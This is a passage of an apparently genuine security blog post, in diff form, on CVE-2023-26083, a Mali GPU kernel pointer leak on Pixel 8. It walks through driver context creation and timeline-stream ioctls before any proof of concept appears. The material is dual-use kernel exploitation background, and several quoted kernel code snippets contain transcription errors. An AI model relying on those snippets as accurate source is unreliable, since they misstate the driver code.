@@ -1,0 +1,919 @@
+[Android](https://www.8ksec.io/category/android/)
+
+# CVE-2023-26083: Kernel Pointer Leakage in Mali GPU's Timeline Stream Message Buffers
+
+By 8kSec Research Team • February 5, 2025
+
+[CVE-2023-26083](https://source.android.com/docs/security/bulletin/2023-07-01) is a kernel address disclosure bug affecting certain versions of the Mali GPU Kernel driver on ARM64 devices. The bug arises because the driver logs raw kernel pointers into a timeline stream ring buffer that is directly accessible to user space. This vulnerability affects various Android devices, including Google Pixel phones, and was found by Project Zero team to be used in the wild.
+
+Now you might wonder about why does a leak matter? Well - On Android, the kernel is typically well-guarded behind strong memory protections and randomization (e.g. KASLR). If an attacker obtains a kernel pointer, they immediately gain knowledge of in-kernel addresses, letting them mount more precise attacks such as return-oriented programming or data-structure overwrites. An attacker can potentially chain the leaked addresses with additional vulnerabilities to escalate privileges or gain arbitrary code execution in the kernel context. We’ll talk about how we can achieve the arbitrary code execution in our next blog post.
+
+In this blog post we’ll talk about:
+
+- Brief introduction to Mali GPU drivers
+- The background of how timeline streams work in the Mali GPU driver.
+- Why kernel pointers end up in user space.
+- A PoC demonstration that shows exactly how the leak is triggered and observed.
+
+Before we dive into the specifics of the vulnerability, let’s establish some context about the Mali GPU and its role in Android devices. In our case we’ll be targeting an Android Pixel 8 device running Android 14.
+
+## Background of Mali GPU on Android Pixel 8
+
+ARM’s Mali GPUs are widely used in mobile devices, including many Android smartphones like the Google Pixel phones. These GPUs are designed to handle graphics processing efficiently, offloading work from the main CPU.
+
+The naming convention for ARM Mali GPU architectures continues to draw inspiration from Norse mythology. Early designs were dubbed “Utgard” and “Midgard” and as the technology evolved, so did the names. They progressed through “Bifrost” and arriving at the most recent “Valhall” series. Today, many modern Android devices, including Google’s latest Pixel phones powered by the custom Tensor system-on-chip (SoC), incorporate GPUs based on the Valhall (and in some cases Bifrost) architecture.
+
+For example, the Pixel 6 series was built around Google’s first-generation Tensor chip featuring an ARM Mali-G78 MP20 GPU which was a Valhall-based design that brought substantial improvements in rendering performance, energy efficiency, and support for advanced compute tasks such as machine learning. The follow-up devices continued this trend with further optimizations in the GPU core, enhanced driver support, and tighter integration with modern graphics APIs like Vulkan and OpenGL ES. For example, while the Pixel 8 featured the ARM Mali-Valhall GPU integrated into the Tensor G3 SoC, the Pixel 9 upgrades to the new Tensor G4 SoC.
+
+The Mali GPU driver acts as an interface between Pixel’s underlying Android operating system and the GPU hardware, managing tasks such as memory allocation, command scheduling, and performance optimization. So basically, the Mali GPU driver provides a critical interface between userspace applications (such as games, media players, and graphical toolkits) and the underlying GPU hardware.
+
+![Mali GPU driver architecture diagram showing the interface between Android userspace applications and Mali GPU hardware, with the kernel driver in between](https://www.8ksec.io/images/blog/cve26083-1.png) Image Reference: <https://security.googleblog.com/2024/09/google-arm-raising-bar-on-gpu-security.html>
+
+In this post we’ll be focusing on an Android Pixel 8 device running the following configuration, and as such all the code references will be pointed towards the `android-gs-shusky-5.15-android14-qpr3` branch at <https://cs.android.com/>.
+
+``` plaintext
+[ro.vendor.build.date]: [Thu Oct 26 19:52:54 UTC 2023]
+```
+
+Here is the output of `lsmod` to confirm usage of Mali.
+
+``` plaintext
+lsmod | grep -i mali
+mali_kbase           1777664  35
+gs_thermal            225280  5 gxp,rio,pixel_em,mali_kbase,exynos_acme
+google_bcl            143360  5 gxp,rio,mali_kbase,gs_thermal,max77759_charger
+mali_pixel             49152  3 mali_kbase
+bts                    77824  9 lwis,rio,mali_kbase,cpif,smfc,g2d,exynos_drm,exynos_mfc,bigwave
+gpu_cooling            40960  1 mali_kbase
+pixel_stat_sysfs       16384  2 mali_pixel,pixel_stat_mm,[permanent]
+slc_pt                 57344  7 lwis,acpm_mbox_test,exynos_mfc,bigwave,mali_pixel,slc_acpm,slc_dummy
+exynos_pd              28672  3 mali_kbase,exynos_devfreq,power_stats
+cmupmucal            1765376  15 gxp,rio,acpm_mbox_test,mali_kbase,cpif,exynos_drm,exynos_acme,exynos_devfreq,gs_thermal,bts,exynos_pm,gpu_cooling,exynos_pd,exynos_cpupm,clk_exynos_gs,[permanent]
+exynos_pm_qos          45056  23 lwis,gxp,rio,dsulat_devfreq,governor_dsulat,arm_memlat_mon,governor_memlat,mali_kbase,memlat_devfreq,cpif,smfc,g2d,exynos_drm,exynos_devfreq,pcie_exynos_gs,gs_thermal,google_bcl,ufs_exynos_gs,exynos_mfc,bigwave,bts,dwc3_exynos_usb,cmupmucal,[permanent]
+dss                   114688  20 dbgcore_dump,mali_kbase,exynos_acme,exynos_devfreq,aoc_core,exynos_mfc,exynos_coresight,ehld,exynos_adv_tracer_s2d,exynos_dm,hardlockup_debug,sjtag_driver,debug_snapshot_debug_kinfo,exynos_debug_test,exynos_ecc_handler,itmon,s3c2410_wdt,exynos_cpupm,cmupmucal,gs_acpm
+exynos_pmu_if          20480  15 mali_kbase,google_bcl,aoc_core,ufs_exynos_gs,exynos_coresight,exynos_pm,exynos_adv_tracer_s2d,phy_exynos_mipi,exynos_adv_tracer,st21nfc,phy_exynos_mipi_dsim,s3c2410_wdt,exynos_cpupm,pinctrl_exynos_gs,cmupmucal
+```
+
+Here is the output of `cat /proc/modules` to confirm usage of Mali.
+
+``` plaintext
+cat /proc/modules | grep -i mali
+mali_kbase 1777664 35 - Live 0x0000000000000000 (OE)
+gs_thermal 225280 5 gxp,rio,pixel_em,mali_kbase,exynos_acme, Live 0x0000000000000000 (OE)
+google_bcl 143360 5 gxp,rio,mali_kbase,gs_thermal,max77759_charger, Live 0x0000000000000000 (OE)
+mali_pixel 49152 3 mali_kbase, Live 0x0000000000000000 (OE)
+bts 77824 9 lwis,rio,mali_kbase,cpif,smfc,g2d,exynos_drm,exynos_mfc,bigwave, Live 0x0000000000000000 (OE)
+gpu_cooling 40960 1 mali_kbase, Live 0x0000000000000000 (OE)
+pixel_stat_sysfs 16384 2 mali_pixel,pixel_stat_mm,[permanent], Live 0x0000000000000000 (OE)
+slc_pt 57344 7 lwis,acpm_mbox_test,exynos_mfc,bigwave,mali_pixel,slc_acpm,slc_dummy, Live 0x0000000000000000 (OE)
+exynos_pd 28672 3 mali_kbase,exynos_devfreq,power_stats, Live 0x0000000000000000 (OE)
+cmupmucal 1765376 15 gxp,rio,acpm_mbox_test,mali_kbase,cpif,exynos_drm,exynos_acme,exynos_devfreq,gs_thermal,bts,exynos_pm,gpu_cooling,exynos_pd,exynos_cpupm,clk_exynos_gs,[permanent], Live 0x0000000000000000 (OE)
+exynos_pm_qos 45056 23 lwis,gxp,rio,dsulat_devfreq,governor_dsulat,arm_memlat_mon,governor_memlat,mali_kbase,memlat_devfreq,cpif,smfc,g2d,exynos_drm,exynos_devfreq,pcie_exynos_gs,gs_thermal,google_bcl,ufs_exynos_gs,exynos_mfc,bigwave,bts,dwc3_exynos_usb,cmupmucal,[permanent], Live 0x0000000000000000 (OE)
+dss 114688 20 dbgcore_dump,mali_kbase,exynos_acme,exynos_devfreq,aoc_core,exynos_mfc,exynos_coresight,ehld,exynos_adv_tracer_s2d,exynos_dm,hardlockup_debug,sjtag_driver,debug_snapshot_debug_kinfo,exynos_debug_test,exynos_ecc_handler,itmon,s3c2410_wdt,exynos_cpupm,cmupmucal,gs_acpm, Live 0x0000000000000000 (OE)
+exynos_pmu_if 20480 15 mali_kbase,google_bcl,aoc_core,ufs_exynos_gs,exynos_coresight,exynos_pm,exynos_adv_tracer_s2d,phy_exynos_mipi,exynos_adv_tracer,st21nfc,phy_exynos_mipi_dsim,s3c2410_wdt,exynos_cpupm,pinctrl_exynos_gs,cmupmucal, Live 0x0000000000000000 (OE)
+```
+
+We’ll spend a bit of time understanding some basic underlying information about the Mali GPU kernel. The Mali GPU kernel driver is a complex piece of software that resides within the Android kernel. You can find the code related to this at <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/>. This directory contains code related to GPU functionality.
+
+In the Mali GPU driver architecture, each client process that interacts with the GPU gets its own private context. This design helps in:
+
+- **Resource Isolation:** Each client has its dedicated GPU address space and memory mappings.
+
+- **Security:** Fault isolation between different user-space processes.
+
+- **Efficient Resource Management:** Individual job submissions and GPU operations are tracked per client.
+
+When a user-space process running on a Pixel device opens the Mali GPU device (for example, via `/dev/maliX`), the GPU driver must create a new, dedicated GPU context for that client. Let’s see how this is done using the file `mali_kbase_core_linux.c` found at <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/mali_kbase_core_linux.c>. The user-space process opening the Mali GPU device, triggers the driver’s open function (`kbase_open()`). This can be seen on line 866 inside `mali_kbase_core_linux.c` at <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/mali_kbase_core_linux.c;l=866>.
+
+``` plaintext
+static int kbase_open(struct inode inode, struct file filp)
+{
+    struct kbase_device *kbdev = NULL;
+    struct kbase_file *kfile;
+    int ret = 0;
+    kbdev = kbase_find_device((int)iminor(inode));
+    if (!kbdev)
+        return -ENODEV;
+
+#if (KERNEL_VERSION(6, 0, 0) > LINUX_VERSION_CODE)
+    /* Set address space operations for page migration */
+    kbase_mem_migrate_set_address_space_ops(kbdev, filp);
+
+#endif
+    /* Device-wide firmware load is moved here from probing to comply with
+     * Android GKI vendor guideline.
+     */
+    ret = kbase_device_firmware_init_once(kbdev);
+    if (ret)
+        goto out;
+    kfile = kbase_file_new(kbdev, filp);
+    if (!kfile) {
+        ret = -ENOMEM;
+        goto out;
+    }
+    filp->private_data = kfile;
+    filp->f_mode |= FMODE_UNSIGNED_OFFSET;
+    return 0;
+out:
+    kbase_release_device(kbdev);
+    return ret;
+}
+```
+
+In the above code you can see that when a client opens the device, the driver calls the function `kbase_file_new()` to allocate and initialize a `kbase_file` structure. `kbase_file` represents the per-file (or per-client) state, and the following snippet shows the structure:
+
+``` plaintext
+struct kbase_file {
+    struct kbase_device *kbdev;
+    struct file *filp;
+    fl_owner_t owner;
+    struct kbase_context *kctx;
+    unsigned long api_version;
+    atomic_t setup_state;
+    struct work_struct destroy_kctx_work;
+    spinlock_t lock;
+    int fops_count;
+    int map_count;
+
+#if IS_ENABLED(CONFIG_DEBUG_FS)
+    wait_queue_head_t zero_fops_count_wait;
+
+#endif
+    wait_queue_head_t event_queue;
+};
+```
+
+Code reference: <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/mali_kbase_defs.h;l=1531>
+
+This structure holds, among other fields, a pointer `kctx` that will later reference the created `kbase_context`. Each time a user space process opens the GPU device, the system associates the new `kbase_file` structure with a new `kbase_context`. Additionally, the `kbase_file` structure contains an `api_version` field that must be set (typically via a handshake) to ensure that the client and the driver agree on the API version before any further interactions.
+
+The source code at <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/mali_kbase_core_linux.c;l=306> shows `kbase_file_new()` .
+
+``` plaintext
+static struct kbase_file *kbase_file_new(struct kbase_device *const kbdev, struct file *const filp)
+{
+    struct kbase_file *const kfile = kmalloc(sizeof(kfile), GFP_KERNEL);
+    if (kfile) {
+        kfile->kbdev = kbdev;
+        kfile->filp = filp;
+        kfile->kctx = NULL;
+        kfile->api_version = 0;
+        atomic_set(&kfile->setup_state, KBASE_FILE_NEED_VSN);
+        /* Store the pointer to the file table structure of current process. */
+        kfile->owner = current->files;
+        INIT_WORK(&kfile->destroy_kctx_work, kbase_file_destroy_kctx_worker);
+        spin_lock_init(&kfile->lock);
+        kfile->fops_count = 0;
+        kfile->map_count = 0;
+        typecheck(typeof(kfile->map_count), typeof(current->mm->map_count));
+
+#if IS_ENABLED(CONFIG_DEBUG_FS)
+        init_waitqueue_head(&kfile->zero_fops_count_wait);
+
+#endif
+        init_waitqueue_head(&kfile->event_queue);
+    }
+    return kfile;
+}
+```
+
+The above snippet shows that `kbase_file_new` creates an object representing a device file. Here `kbdev` is an instance of the GPU platform device, allocated from the probe method of the driver, and `filp` is pointer to the struct file corresponding to device file `/dev/maliXX` instance, passed to the file’s open method. This function always gets called in Userspace context, and returns address of an object representing a simulated device file, or NULL on failure.
+
+Next, like we said - before a context is created the client must set the API version. The function `kbase_file_set_api_version()` as shown at <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/mali_kbase_core_linux.c;l=346> stores the major and minor version numbers in the `kfile->api_version` field and updates the file’s internal state (the atomic variable `setup_state`) so that the next step which is the context creation is allowed. This ordering is critical because the API version is later passed into the context.
+
+This can be seen in the function `kbase_file_get_api_version()` at the same link:
+
+``` plaintext
+static unsigned long kbase_file_get_api_version(struct kbase_file *const kfile)
+{
+    if (WARN_ON(!kfile))
+        return 0;
+    if (atomic_read(&kfile->setup_state) < KBASE_FILE_NEED_CTX)
+        return kfile->api_version;
+}
+```
+
+Next, the focus will be on creating the `kbase_context`. The actual creation of the GPU context is done by the function `kbase_file_create_kctx()`. The code for this can be found at <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/mali_kbase_core_linux.c;l=807>. An annotated excerpt from that function is shown below:
+
+``` plaintext
+static int kbase_file_create_kctx(struct kbase_file *const kfile,
+                                  base_context_create_flags const flags)
+{
+    struct kbase_device *kbdev = NULL;
+    struct kbase_context *kctx = NULL;
+
+#if IS_ENABLED(CONFIG_DEBUG_FS)
+    char kctx_name[64];
+
+#endif
+    if (WARN_ON(!kfile))
+        return -EINVAL;
+    /* Only proceed if the setup state indicates that the context creation is pending.
+     * The atomic_cmpxchg() here atomically changes the state from KBASE_FILE_NEED_CTX to
+     * KBASE_FILE_CTX_IN_PROGRESS. If the state was not KBASE_FILE_NEED_CTX, then some other
+     * thread is already creating the context.
+     */
+    if (atomic_cmpxchg(&kfile->setup_state, KBASE_FILE_NEED_CTX,
+                       KBASE_FILE_CTX_IN_PROGRESS) != KBASE_FILE_NEED_CTX)
+        return -EPERM;
+    kbdev = kfile->kbdev;
+    /* Create a new context. The call to kbase_create_context() is where the memory for the
+     * kbase_context is allocated and its fields are initialized. Note that several parameters
+     * are passed in:
+     *   - kbdev: pointer to the device,
+     *   - in_compat_syscall(): flag indicating if the call comes from a compatibility (32-bit)
+     *     system call,
+     *   - flags: creation flags (of type base_context_create_flags),
+     *   - kfile->api_version: the API version established in the handshake,
+     *   - kfile: the file structure associated with this context.
+     */
+    kctx = kbase_create_context(kbdev, in_compat_syscall(), flags,
+                                kfile->api_version, kfile);
+    if (!kctx)
+        return -ENOMEM;
+    /* If the device has the default infinite cache flag active, set the corresponding flag
+     * in the context.
+     */
+    if (kbdev->infinite_cache_active_default)
+        kbase_ctx_flag_set(kctx, KCTX_INFINITE_CACHE);
+
+#if IS_ENABLED(CONFIG_DEBUG_FS)
+    /* If debugfs support is enabled, create a directory for this context under the
+     * driver's debugfs tree.
+     */
+    if (unlikely(!scnprintf(kctx_name, 64, "%d_%d", kctx->tgid, kctx->id)))
+        return -ENOMEM;
+    mutex_init(&kctx->mem_profile_lock);
+    kctx->kctx_dentry = debugfs_create_dir(kctx_name, kbdev->debugfs_ctx_directory);
+    if (IS_ERR_OR_NULL(kctx->kctx_dentry)) {
+        dev_warn(kbdev->dev, "couldn't create debugfs dir for kctxn");
+    } else {
+        debugfs_create_file("infinite_cache", 0644, kctx->kctx_dentry, kctx,
+                            &kbase_infinite_cache_fops);
+        debugfs_create_file("force_same_va", 0600, kctx->kctx_dentry, kctx,
+                            &kbase_force_same_va_fops);
+        kbase_context_debugfs_init(kctx);
+    }
+
+#endif /* CONFIG_DEBUG_FS */
+    dev_dbg(kbdev->dev, "created base contextn");
+    /* Save the created context into the kbase_file structure and mark the setup as complete.
+     */
+    kfile->kctx = kctx;
+    atomic_set(&kfile->setup_state, KBASE_FILE_COMPLETE);
+    return 0;
+}
+```
+
+The code looks long, but basically does the following:
+
+- **State Transition:** The function first uses an atomic compare-and-swap on `kfile->setup_state` to ensure that only one thread creates the context. If the state is not exactly `KBASE_FILE_NEED_CTX`, the function returns with an error.
+
+- **Context Creation:** The actual context is allocated by calling `kbase_create_context()`. This function allocates a new `kbase_context` and initializes its members (such as process ID, GPU address space information, job scheduler state, etc.). The context is also passed the API version and flags that control aspects of its behavior.
+
+- **DebugFS Integration:** If `CONFIG_DEBUG_FS` is enabled, the function sets up a debugfs directory for the new context (naming it based on the context’s thread group ID and a unique context ID) and creates files such as “infinite_cache” and “force_same_va” to allow run-time debugging and tuning.
+
+- **Finalization:** Finally, the created context pointer is stored in `kfile->kctx`, and the `setup_state` is updated to `KBASE_FILE_COMPLETE` so that later operations (for example, file operations or ioctls) know that the context is ready.
+
+Once all the above steps are completed, finally, the context is ready for use. Once created, the `kbase_context` is used by subsequent file operations (such as ioctl calls, memory mapping, job submission, etc.). For example, functions like `kbase_file_get_kctx_if_setup_complete()` check that the setup state is complete and return the context pointer for further operations.
+
+If the client later closes the file, functions such as `kbase_file_delete()` will ensure that the context is destroyed. This is done after proper cleanup such as unmapping memory and stopping scheduled jobs.
+
+So basically, when a user application on a Pixel 8 device wishes to use the Mali GPU, it must first open the GPU device file (for example, `/dev/maliXX`) and then issue a series of ioctl calls. These ioctl calls initialize the necessary kernel structures and, ultimately, create a `kbase_context` object. For reference you can find the exact source code for it in `struct kbase_context` at: <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/mali_kbase_defs.h;l=1989>
+
+The `kbase_context` encapsulates the execution environment for the application’s interactions with the GPU. Here is a simplified snippet of what it looks like.
+
+``` plaintext
+struct kbase_context {
+    /* Pointer to the associated GPU device */
+    struct kbase_device *kbdev;
+    /* Process ID of the owner */
+    pid_t pid;
+    /* Reference counter for the context */
+    atomic_t refcount;
+    /* Other fields for scheduling, command queues, etc. */
+    // ... (additional members defined by the driver)
+};
+```
+
+This structure is allocated and initialized when an application opens the driver file and sets up its execution environment for interacting with the GPU.
+
+So like we said, the creation of the `kbase_context` is typically initiated by ioctl commands. Now, in case you are wondering where the ioctl handling is done, take a look at the function `kbase_kfile_ioctl` inside `mali_kbase_core_linux.c`. You can find it at the link <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/mali_kbase_core_linux.c;l=1945>. The `case` statement in the function will give you a list of all the ioctl commands.
+
+We are not going to discuss every single ioctl command you see in the link, but here is the complete list of ioctl commands you will find in the function along with its short description.
+
+| IOCTL Command | Description |
+|----|----|
+| `KBASE_IOCTL_VERSION_CHECK` | Perform API version handshake. |
+| `KBASE_IOCTL_VERSION_CHECK_RESERVED` | Dummy/reserved handshake for version checking. |
+| `KBASE_IOCTL_SET_FLAGS` | Set driver configuration flags. |
+| `KBASE_IOCTL_APC_REQUEST` | Request an asynchronous processing (APC) operation. *(if enabled)* |
+| `KBASE_IOCTL_KINSTR_PRFCNT_ENUM_INFO` | Retrieve performance counter enumeration info. |
+| `KBASE_IOCTL_KINSTR_PRFCNT_SETUP` | Set up performance counter instrumentation. |
+| `KBASE_IOCTL_GET_GPUPROPS` | Get GPU properties. |
+| `KBASE_IOCTL_JOB_SUBMIT` | Submit a GPU job. *(if enabled)* |
+| `KBASE_IOCTL_POST_TERM` | Post a termination request. *(if enabled)* |
+| `KBASE_IOCTL_MEM_ALLOC` | Allocate memory on the GPU. |
+| `KBASE_IOCTL_MEM_ALLOC_EX` | Extended memory allocation. *(if enabled)* |
+| `KBASE_IOCTL_MEM_QUERY` | Query memory allocation details. |
+| `KBASE_IOCTL_MEM_FREE` | Free allocated GPU memory. |
+| `KBASE_IOCTL_DISJOINT_QUERY` | Query information about disjoint memory regions. |
+| `KBASE_IOCTL_GET_DDK_VERSION` | Retrieve the Device Driver Kit version. |
+| `KBASE_IOCTL_MEM_JIT_INIT` | Initialize memory for Just-In-Time (JIT) compilation. |
+| `KBASE_IOCTL_MEM_EXEC_INIT` | Initialize executable memory. |
+| `KBASE_IOCTL_MEM_SYNC` | Synchronize memory between CPU and GPU. |
+| `KBASE_IOCTL_MEM_FIND_CPU_OFFSET` | Find CPU-side offset within allocated memory. |
+| `KBASE_IOCTL_MEM_FIND_GPU_START_AND_OFFSET` | Find GPU start address and corresponding offset. |
+| `KBASE_IOCTL_GET_CONTEXT_ID` | Retrieve the context identifier. |
+| `KBASE_IOCTL_TLSTREAM_ACQUIRE` | Acquire a timeline log stream. |
+| `KBASE_IOCTL_TLSTREAM_FLUSH` | Flush the timeline log stream. |
+| `KBASE_IOCTL_MEM_COMMIT` | Commit memory changes. |
+| `KBASE_IOCTL_MEM_ALIAS` | Create an alias for a memory allocation. |
+| `KBASE_IOCTL_MEM_IMPORT` | Import externally allocated memory. |
+| `KBASE_IOCTL_MEM_FLAGS_CHANGE` | Change memory allocation flags. |
+| `KBASE_IOCTL_STREAM_CREATE` | Create a new stream. |
+| `KBASE_IOCTL_FENCE_VALIDATE` | Validate a synchronization fence. |
+| `KBASE_IOCTL_MEM_PROFILE_ADD` | Add a memory profiling entry. |
+| `KBASE_IOCTL_SOFT_EVENT_UPDATE` | Update soft event settings. *(if enabled)* |
+| `KBASE_IOCTL_STICKY_RESOURCE_MAP` | Map a sticky resource. |
+| `KBASE_IOCTL_STICKY_RESOURCE_UNMAP` | Unmap a sticky resource. |
+| `KBASE_IOCTL_KINSTR_JM_FD` | Retrieve job manager file descriptor (instrumentation). *(if enabled)* |
+| `KBASE_IOCTL_GET_CPU_GPU_TIMEINFO` | Get CPU and GPU timing information. |
+| `KBASE_IOCTL_HWCNT_SET` | Set hardware counters. *(if applicable)* |
+| `KBASE_IOCTL_CINSTR_GWT_START` | Start GPU instrumentation (CINSTR GWT). |
+| `KBASE_IOCTL_CINSTR_GWT_STOP` | Stop GPU instrumentation (CINSTR GWT). |
+| `KBASE_IOCTL_CINSTR_GWT_DUMP` | Dump GPU instrumentation data. |
+| `KBASE_IOCTL_CS_EVENT_SIGNAL` | Signal a command stream event. |
+| `KBASE_IOCTL_CS_QUEUE_REGISTER` | Register a command stream queue. |
+| `KBASE_IOCTL_CS_QUEUE_REGISTER_EX` | Register a command stream queue (extended). |
+| `KBASE_IOCTL_CS_QUEUE_TERMINATE` | Terminate a command stream queue. |
+| `KBASE_IOCTL_CS_QUEUE_BIND` | Bind a command stream queue. |
+| `KBASE_IOCTL_CS_QUEUE_KICK` | Kick (trigger) a command stream queue. |
+| `KBASE_IOCTL_CS_QUEUE_GROUP_CREATE_1_6` | Create a command stream queue group (version 1.6). |
+| `KBASE_IOCTL_CS_QUEUE_GROUP_CREATE_1_18` | Create a command stream queue group (version 1.18). |
+| `KBASE_IOCTL_CS_QUEUE_GROUP_CREATE` | Create a command stream queue group. |
+| `KBASE_IOCTL_CS_QUEUE_GROUP_TERMINATE` | Terminate a command stream queue group. |
+| `KBASE_IOCTL_KCPU_QUEUE_CREATE` | Create a KCPU queue. |
+| `KBASE_IOCTL_KCPU_QUEUE_DELETE` | Delete a KCPU queue. |
+| `KBASE_IOCTL_KCPU_QUEUE_ENQUEUE` | Enqueue a command into the KCPU queue. |
+| `KBASE_IOCTL_CS_TILER_HEAP_INIT` | Initialize the command stream tiler heap. |
+| `KBASE_IOCTL_CS_TILER_HEAP_INIT_1_13` | Initialize tiler heap (version 1.13). |
+| `KBASE_IOCTL_CS_TILER_HEAP_TERM` | Terminate the command stream tiler heap. |
+| `KBASE_IOCTL_CS_GET_GLB_IFACE` | Get the global interface for command streams. |
+| `KBASE_IOCTL_CS_CPU_QUEUE_DUMP` | Dump CPU queue info for command stream. |
+| `KBASE_IOCTL_READ_USER_PAGE` | Read a page from user-space. |
+| `KBASE_IOCTL_TLSTREAM_STATS` | Retrieve trace log stream statistics. *(for unit tests)* |
+| `KBASE_IOCTL_CONTEXT_PRIORITY_CHECK` | Check the priority of the current context. |
+| `KBASE_IOCTL_SET_LIMITED_CORE_COUNT` | Set the limited core count for processing. |
+| `KBASE_IOCTL_BUFFER_LIVENESS_UPDATE` | Update the liveness state of a buffer. |
+
+As we can see in the above table, the Mali driver provides numerous ioctls’ for GPU tasks, memory management, CPU queues, etc. The one we are most interested in for the CVE is the `KBASE_IOCTL_TLSTREAM_ACQUIRE` command. So what is this Timeline Stream? How does it impact the driver interaction? Let’s look at it in the next section.
+
+### The Role of Timeline Streams
+
+The timeline stream is a diagnostic/logging mechanism for the Mali GPU driver. Whenever specific events happen in the driver (such as queue creation, GPU job completion, fence waiting), the driver code `gathers`, `serializes`, and `writes` the diagnostic and operational information to a ring buffer. The code for the timeline portion can be found at <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/tl/>. A user-space application can access this timeline using an ioctl (`KBASE_IOCTL_TLSTREAM_ACQUIRE`), obtaining a file descriptor that grants read access to the ring buffer. The purpose is to read the recorded events. You can see this in the `case` loop at <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/mali_kbase_core_linux.c;l=2064>. A snippet of this is shown below.
+
+``` plaintext
+case KBASE_IOCTL_TLSTREAM_ACQUIRE:
+        KBASE_HANDLE_IOCTL_IN(KBASE_IOCTL_TLSTREAM_ACQUIRE, kbase_api_tlstream_acquire,
+                      struct kbase_ioctl_tlstream_acquire, kctx);
+        break;
+```
+
+If we look for the function `kbase_api_tlstream_acquire`, we can find its definition at the link <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/mali_kbase_core_linux.c;l=1344>. A snippet of this is shown below:
+
+``` plaintext
+static int kbase_api_tlstream_acquire(struct kbase_context *kctx,
+                      struct kbase_ioctl_tlstream_acquire *acquire)
+{
+    return kbase_timeline_io_acquire(kctx->kbdev, acquire->flags);
+}
+```
+
+The definition for this `kbase_timeline_io_acquire`, can be found at: <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/tl/mali_kbase_timeline_io.c;l=361>. Reference snippet of code is provided below:
+
+``` plaintext
+int kbase_timeline_io_acquire(struct kbase_device *kbdev, u32 flags)
+{
+    /* The timeline stream file operations structure. */
+    static const struct file_operations kbasep_tlstream_fops = {
+        .owner = THIS_MODULE,
+        .release = kbasep_timeline_io_release,
+        .read = kbasep_timeline_io_read,
+        .poll = kbasep_timeline_io_poll,
+        .fsync = kbasep_timeline_io_fsync,
+    };
+    int err;
+    if (!timeline_is_permitted())
+        return -EPERM;
+    if (WARN_ON(!kbdev) || (flags & ~BASE_TLSTREAM_FLAGS_MASK))
+        return -EINVAL;
+    err = kbase_timeline_acquire(kbdev, flags);
+    if (err)
+        return err;
+    err = anon_inode_getfd("[mali_tlstream]", &kbasep_tlstream_fops, kbdev->timeline,
+                   O_RDONLY | O_CLOEXEC);
+    if (err < 0)
+        kbase_timeline_release(kbdev->timeline);
+    return err;
+}
+```
+
+So based on the above snippets, and the provided links we can see that the function `kbase_api_tlstream_acquire` handles the `KBASE_IOCTL_TLSTREAM_ACQUIRE` ioctl command by invoking `kbase_timeline_io_acquire`, which acquires the timeline stream based on provided flags. Once you have that file descriptor, you can continuously poll or read the ring buffer to get real-time GPU driver event messages. So basically, the user simply calls `ioctl(fd, KBASE_IOCTL_TLSTREAM_ACQUIRE, &arg)`. If successful, the return value is a new file descriptor (or sometimes the same descriptor in certain driver versions) that you can read to retrieve the trace data.
+
+In case you are wondering what `KBASE_HANDLE_IOCTL_IN` looks like, we can find it at <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/mali_kbase_core_linux.c;l=1880>. A snippet of it is shown below:
+
+``` plaintext
+#define KBASE_HANDLE_IOCTL_IN(cmd, function, type, arg)
+    do {
+        type param;
+        int ret, err;
+        dev_dbg(arg->kbdev->dev, "Enter ioctl %sn", #function);
+        BUILD_BUG_ON(_IOC_DIR(cmd) != _IOC_WRITE);
+        BUILD_BUG_ON(sizeof(param) != _IOC_SIZE(cmd));
+        err = copy_from_user(¶m, uarg, sizeof(param));
+        if (err)
+            return -EFAULT;
+        ret = function(arg, ¶m);
+        dev_dbg(arg->kbdev->dev, "Return %d from ioctl %sn", ret, #function); 
+        return ret;
+    } while (0)
+}
+```
+
+This timeline steam process aids in debugging, performance monitoring, and other diagnostic tasks. The timeline stream operates by structuring messages in a specific format:
+
+- Packet Header
+
+- **Message ID**
+
+- **Serialized Message Buffer**
+
+To look at the **Packet Header** you can see the code at <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/mali_kbase_mipe_proto.h;l=68>.
+
+When it comes to **Message ID**, you can see the code at <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/tl/mali_kbase_tracepoints.c;l=34>. A snippet of this is shown below:
+
+``` c
+enum tl_msg_id_obj {
+    KBASE_TL_NEW_CTX,
+    KBASE_TL_NEW_GPU,
+    KBASE_TL_NEW_LPU,
+    KBASE_TL_NEW_ATOM,
+    KBASE_TL_NEW_AS,
+    KBASE_TL_DEL_CTX,
+    KBASE_TL_DEL_ATOM,
+    KBASE_TL_LIFELINK_LPU_GPU,
+    KBASE_TL_LIFELINK_AS_GPU,
+    ...
+    KBASE_TL_KBASE_KCPUQUEUE_ENQUEUE_FENCE_WAIT,
+    ...
+};
+```
+
